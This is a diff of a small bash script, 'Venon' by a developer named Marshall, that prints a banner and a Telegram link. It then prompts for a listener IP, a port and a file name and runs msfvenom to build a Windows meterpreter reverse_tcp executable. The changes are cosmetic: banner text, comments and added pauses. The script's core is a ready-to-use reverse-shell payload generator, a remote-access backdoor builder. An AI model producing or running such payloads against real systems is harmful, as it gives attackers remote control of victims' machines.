@@ -1,7 +1,4 @@
 #!/bin/bash
-# ===============================
-# Venon Script by Marshall
-# ===============================
 
 # Colors
 Red='\033[0;31m'
@@ -11,7 +8,7 @@ Blue='\033[0;34m'
 Purple='\033[0;35m'
 Cyan='\033[0;36m'
 White='\033[1;37m'
-NC='\033[0m' # No Color (reset)
+NC='\033[0m' # No Color
 
 clear   # clears screen
 sleep 1
@@ -30,7 +27,7 @@ echo -e "             \\ V / | |___| |\\  | |_| | |  | | "
 echo -e "              \\_/  |_____|_| \\_|\\___/|_|  |_| ${NC}"
 echo
 sleep 0.5
-echo -e "                   ${Green}By Marshall ${NC}"
+echo -e "                   ${Green}By M A R S H A L L ${NC}"
 sleep 0.5
 echo -e "${Yellow}       [+]===================================>"
 echo -e ""
@@ -38,9 +35,8 @@ echo -e "${Blue}[+] https://t.me/Marshlyte ${NC}"
 echo -e "${Purple}[+] Use responsibly ${NC}"
 sleep 1
 
-# ===============================
+
 # Check if Metasploit is installed
-# ===============================
 
 if command -v msfconsole >/dev/null 2>&1; then
     echo "✅ Metasploit is already installed."
@@ -52,10 +48,10 @@ if command -v msfconsole >/dev/null 2>&1; then
     read -p "Enter host IP (LHOST): " lhost
     read -p "Enter listening port (LPORT): " lport
     read -p "Give name to your payload (eg: payload.exe): " payload_name
-
+    sleep 0.5
     echo -e "${Green}[+] Generating payload...${NC}"
     msfvenom -p windows/meterpreter/reverse_tcp LHOST=$lhost LPORT=$lport -f exe -o $payload_name
-
+    sleep 0.5
     if [ $? -eq 0 ]; then
         echo -e "${Green}[+] Payload generated successfully: ${payload_name}${NC}"
     else
